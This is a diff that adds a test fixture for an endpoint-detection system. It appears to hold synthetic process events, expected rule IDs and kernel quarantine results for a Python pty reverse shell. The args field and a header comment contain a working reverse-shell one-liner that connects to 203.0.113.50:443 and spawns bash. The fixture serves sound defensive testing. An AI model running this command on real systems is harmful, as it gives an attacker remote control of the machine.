@@ -1,0 +1,13 @@
+# python -c 'import socket,pty,os; s=socket.socket(); s.connect(("203.0.113.50",443)); ...; pty.spawn("/bin/bash")'
+# The shell's stdio is a pty, not the socket, so the parent's network activity gives it away.
+# After quarantine both processes keep trying and get denied in the kernel.
+# expect: EDR-1003 EDR-1801
+# expect-not: EDR-1001
+# expect-kernel: restrict pid=3001 flags=0x3, restrict pid=3000 flags=0x3
+{"ts_ms":1796200000000,"pid":3000,"tgid":3000,"ppid":2990,"uid":1000,"gid":1000,"euid":1000,"comm":"python3","kind":"exec","filename":"/usr/bin/python3","args":["python3","-c","import socket,pty,os;s=socket.socket();s.connect(('203.0.113.50',443));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn('/bin/bash')"],"dev":2049,"ino":3333,"mtime":1700000000}
+{"ts_ms":1796200000015,"pid":3000,"tgid":3000,"ppid":2990,"uid":1000,"gid":1000,"euid":1000,"comm":"python3","kind":"connect","daddr":"203.0.113.50","dport":443,"proto":"tcp"}
+{"ts_ms":1796200000020,"pid":3000,"tgid":3000,"ppid":2990,"uid":1000,"gid":1000,"euid":1000,"comm":"python3","kind":"fork","child_tgid":3001}
+{"ts_ms":1796200000025,"pid":3001,"tgid":3001,"ppid":3000,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","kind":"exec","filename":"/usr/bin/bash","args":["/bin/bash"],"dev":2049,"ino":4444,"mtime":1700000000}
+{"ts_ms":1796200002000,"pid":3001,"tgid":3001,"ppid":3000,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","verdict":"denied","reason":"restricted","kind":"exec","filename":"/usr/bin/id","dev":2049,"ino":5555}
+{"ts_ms":1796200002500,"pid":3001,"tgid":3001,"ppid":3000,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","verdict":"denied","reason":"restricted","kind":"exec","filename":"/usr/bin/whoami","dev":2049,"ino":5556}
+{"ts_ms":1796200003000,"pid":3000,"tgid":3000,"ppid":2990,"uid":1000,"gid":1000,"euid":1000,"comm":"python3","verdict":"denied","reason":"restricted","kind":"connect","daddr":"203.0.113.50","dport":443,"proto":"tcp"}
